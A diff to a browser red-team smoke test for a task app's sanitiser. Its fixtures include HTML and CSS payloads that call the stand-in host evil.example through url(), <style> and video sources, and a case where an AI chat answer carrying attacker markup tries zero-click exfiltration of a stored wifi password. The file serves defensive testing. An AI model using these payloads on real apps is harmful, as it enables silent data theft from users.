@@ -9,9 +9,9 @@
      RTC2-04                      the app's own styled markup still renders (table alignment, image width, callouts,
                                   colours, task links, KaTeX-shaped declarations, media blocks wait for play)
      RTC2-05 SUP-R2-03            plug-in catalogue: a manifest.json install is pinned over manifest + code (fail closed)
-   Run: NODE_PATH=/opt/node22/lib/node_modules node test/redteam-client2.smoke.js   (ONLY=RTC2-02 runs one) */
+   Run: node app/test/redteam-client2.smoke.js   (ONLY=RTC2-02 runs one) */
 "use strict";
-const { chromium } = require("playwright");
+const { browserType: chromium, settle } = require("./browser-lib.js"); // TRELLIS_BROWSER picks the engine (default chromium)
 const path = require("path");
 const fs = require("fs");
 const crypto = require("crypto");
@@ -106,13 +106,13 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
   for (const withLibs of [true, false]) {
     await T("RTC2-01" + (withLibs ? "a" : "b"), async ({ p, ev, wait, ok, go }) => {
       await ev(() => { createTask({ title: "Home wifi", status: "reference", notes: "WIFI=hunter2" }); });
-      await go("ai-chat"); await wait(200);
-      await p.fill("#afaChatQ", "What is my WIFI= setup?"); await p.keyboard.press("Enter"); await wait(1000);
+      await go("ai-chat"); await settle(p);
+      await p.fill("#afaChatQ", "What is my WIFI= setup?"); await p.keyboard.press("Enter"); await settle(p);
       const r = await ev(() => { const el = [...document.querySelectorAll(".afa-chat-log .afa-msg.assistant")].pop(); if (!el) return null; return { text: el.innerText, styled: [...el.querySelectorAll("[style]")].map(e => e.getAttribute("style")), styles: el.querySelectorAll("style").length, fixed: [...el.querySelectorAll("*")].some(e => getComputedStyle(e).position === "fixed"), bodyBg: getComputedStyle(document.body).backgroundImage }; });
       ok(r && /summary/.test(r.text), "the injected answer was rendered (" + (withLibs && haveLibs ? "marked + DOMPurify" : "built-in renderer") + ")");
       ok(r.styled.length === 0 && r.styles === 0, "no style attribute and no <style> survive in the AI answer: " + JSON.stringify(r.styled));
       ok(!r.fixed && r.bodyBg === "none", "no position:fixed overlay, the app's background untouched");
-      await wait(400);
+      await settle(p);
       ok(hits(p.reqs).length === 0, "zero-click: no request to the attacker (escaped url(), image-set, <style>): " + hits(p.reqs).join(","));
       // aiHTML directly: every vector of the matrix, only the designed click-to-load image placeholders remain
       const ai = await ev(V => V.map(([k, h]) => { const d = document.createElement("div"); d.innerHTML = TrellisSafe.aiHTML(notesMarkdownHTML(h)); return [k, d.querySelectorAll("[style], style, audio, video, source, track, picture, input[type=image], iframe, object, embed, link, meta, image, use, [srcset], [background], [ping], [poster]").length, d.querySelectorAll("img").length]; }), VECTORS);
@@ -137,7 +137,7 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
     await T("RTC2-02" + (withLibs ? "a" : "b"), async ({ p, ev, wait, ok }) => {
       const notes = "Weekly review notes\n\n" + VECTORS.map(([k, h]) => `${k}: ${h}`).join("\n\n");
       const id = await ev(nt => { const t = createTask({ title: "Weekly review", status: "next", notes: nt }); S.ui.notesMode = {}; return t.id; }, notes);
-      await ev(id => { openDrawer(id); }, id); await wait(1200);
+      await ev(id => { openDrawer(id); }, id); await settle(p);
       const r = await ev(() => { const pv = document.getElementById("d-notes-preview"); if (!pv) return null;
         return { styled: [...pv.querySelectorAll("[style]")].map(e => e.getAttribute("style")), styleEls: pv.querySelectorAll("style").length, docStyles: [...document.querySelectorAll("style")].filter(s => /evil\.example/.test(s.textContent)).length,
           fixed: [...pv.querySelectorAll("*")].filter(e => getComputedStyle(e).position === "fixed").length, classes: [...pv.querySelectorAll(".modal-backdrop")].length,
@@ -150,7 +150,7 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
       ok((!withLibs || !haveLibs || r.media.length >= 4) && r.media.every(m => /^none\|false\|false\|0$/.test(m)), "audio / video stay players that fetch nothing until play (preload=none, no autoplay, poster or track): " + r.media.join(" ; "));
       ok(r.left === 0, "srcset, background, ping, <input type=image>, <picture> sources, frames, objects, links and metas are gone");
       ok(r.imgs.every(x => x === "no-referrer"), "note images keep referrerpolicy=no-referrer (" + r.imgs.length + ")");
-      await wait(600);
+      await settle(p);
       const got = hits(p.reqs);
       ok(got.every(k => IMG_OK.includes(k)), "zero-click requests only for the designed note images: " + got.join(","));
     }, { libs: withLibs });
@@ -159,9 +159,9 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
   /* RTC2-03 (WEB-R2-01 fix 4): the safety net catches CSS and media that reach rendered notes / AI answers without a renderer */
   await T("RTC2-03", async ({ p, ev, wait, ok }) => {
     const id = await ev(() => createTask({ title: "Net", status: "next", notes: "hello" }).id);
-    await ev(id => openDrawer(id), id); await wait(500);
+    await ev(id => openDrawer(id), id); await settle(p);
     await ev(() => { const pv = document.getElementById("d-notes-preview"); pv.insertAdjacentHTML("beforeend", `<p id="netp" style="background-image:\\75rl('https://evil.example/n?c=net-esc');color:red">x</p><div id="netfix" style="position:fixed;inset:0;z-index:99999">o</div><style id="nets">body{background:url(https://evil.example/n?c=net-style)}</style><video id="netv" preload="auto" src="https://evil.example/n?c=net-video"></video>`); });
-    await wait(500);
+    await settle(p);
     const r = await ev(() => ({ p: document.getElementById("netp").getAttribute("style"), f: document.getElementById("netfix").getAttribute("style"), s: !!document.getElementById("nets"), v: document.getElementById("netv").getAttribute("preload") }));
     ok(r.p === "color:red" && r.f === null && !r.s && r.v === "none", "net: escaped url() dropped (colour kept), overlay unstyled, <style> removed, video quiet: " + JSON.stringify(r));
     ok(hits(p.reqs).length === 0, "no request to the attacker: " + hits(p.reqs).join(","));
@@ -198,7 +198,7 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
     const good = "trellis.toast('m')", evil = "trellis.toast('swapped')";
     const sha = s => crypto.createHash("sha256").update(s).digest("hex");
     const pins = { manOnly: sha(manifest), both: sha(Buffer.concat([Buffer.from(manifest), Buffer.from(good)])) };
-    await go("settings/integrations"); await wait(300);
+    await go("settings/integrations"); await settle(p);
     await ev(({ manifest, good, evil, pins }) => {
       const enc = s => new TextEncoder().encode(s);
       window.__code = good;
@@ -211,17 +211,17 @@ const hits = reqs => [...new Set(reqs.filter(u => /evil\.example/.test(u)).map(u
         throw { message: "404" }; };
       void evil;
     }, { manifest, good, evil, pins });
-    await p.locator('form[data-form="w10i-idx"] input[name="url"]').fill("https://plugins.example/index.json"); await p.locator('form[data-form="w10i-idx"] button').first().click(); await wait(400);
-    await p.locator('[data-w10i-cat="net.x.m"] button').click(); await wait(300);
+    await p.locator('form[data-form="w10i-idx"] input[name="url"]').fill("https://plugins.example/index.json"); await p.locator('form[data-form="w10i-idx"] button').first().click(); await settle(p);
+    await p.locator('[data-w10i-cat="net.x.m"] button').click(); await settle(p);
     ok(/doesn't match the catalogue's SHA-256/.test(await p.locator('[data-w10i-msg="plg"]').innerText()) && await p.locator("[data-w10i-review]").count() === 0, "a pin over manifest.json alone no longer passes (it doesn't cover the code that runs)");
-    await p.locator('[data-w10i-cat="net.x.n"] button').click(); await wait(300);
+    await p.locator('[data-w10i-cat="net.x.n"] button').click(); await settle(p);
     ok((await p.locator("[data-w10i-sha]").innerText()) === pins.both && (await p.locator("[data-w10i-sha-covers]").getAttribute("data-w10i-sha-covers")) === "manifest.json + main.js" && await p.locator("[data-w10i-sha-ok]").count() === 1, "manifest + code pinned: review shows that hash, what it covers and the catalogue match");
-    await p.locator('[data-act="w10i-plg-cancel"]').click(); await wait(200);
+    await p.locator('[data-act="w10i-plg-cancel"]').click(); await settle(p);
     await ev(evil => { window.__code = evil; }, evil);
-    await p.locator('[data-w10i-cat="net.x.n"] button').click(); await wait(300);
+    await p.locator('[data-w10i-cat="net.x.n"] button').click(); await settle(p);
     ok(/doesn't match the catalogue's SHA-256/.test(await p.locator('[data-w10i-msg="plg"]').innerText()) && await p.locator("[data-w10i-review]").count() === 0, "plugin.js swapped behind a matching manifest.json: refused (fail closed)");
     // a direct URL install (no pin) shows the fingerprint of what runs and claims no match
-    await p.locator('form[data-form="w10i-plg-url"] input[name="url"]').fill("https://x.example/r/manifest.json"); await p.locator('form[data-form="w10i-plg-url"] button').click(); await wait(400);
+    await p.locator('form[data-form="w10i-plg-url"] input[name="url"]').fill("https://x.example/r/manifest.json"); await p.locator('form[data-form="w10i-plg-url"] button').click(); await settle(p);
     ok((await p.locator("[data-w10i-sha]").innerText()) === sha(Buffer.concat([Buffer.from(manifest), Buffer.from(evil)])) && await p.locator("[data-w10i-sha-ok]").count() === 0, "unpinned install: SHA-256 of manifest + code shown, no 'matches the catalogue' claim");
   });
 
